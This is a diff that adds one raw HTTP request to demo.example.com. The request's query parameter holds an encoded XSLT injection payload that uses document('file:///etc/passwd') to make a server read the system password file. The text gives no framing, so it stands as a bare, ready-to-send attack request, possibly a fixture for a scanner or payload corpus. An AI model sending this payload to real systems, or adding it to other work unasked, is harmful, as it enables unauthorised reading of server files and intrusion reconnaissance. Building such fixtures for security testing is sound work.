@@ -1,0 +1,4 @@
+GET /a?q=%26%23x3C;xsl:value-of%20select%3D%26%23x22;document(%26%23x27;file:///etc/passwd%26%23x27;)%26%23x22;/%26%23x3E; HTTP/1.1
+Host: demo.example.com
+Connection: close
+
